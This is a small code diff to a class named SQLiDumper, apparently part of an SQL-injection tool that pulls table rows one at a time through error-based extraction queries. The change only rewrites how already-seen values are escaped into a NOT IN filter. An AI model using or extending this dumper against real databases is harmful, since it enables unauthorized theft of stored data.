@@ -1489,7 +1489,8 @@ class SQLiDumper:
                     if rows:
                         # Use first column as filter to get next rows
                         seen = [r.get(columns[0], '') for r in rows]
-                        not_in = f" AND {columns[0]} NOT IN ({','.join("'" + s.replace(chr(39), chr(39)+chr(39)) + "'" for s in seen)})"
+                        escaped_vals = [("'" + s.replace(chr(39), chr(39)+chr(39)) + "'") for s in seen]
+                        not_in = f" AND {columns[0]} NOT IN ({','.join(escaped_vals)})"
                     val = await self._error_extract(
                         sqli, session,
                         f"SELECT TOP 1 {concat_parts} FROM {table} WHERE 1=1{_nn_and}{not_in}"
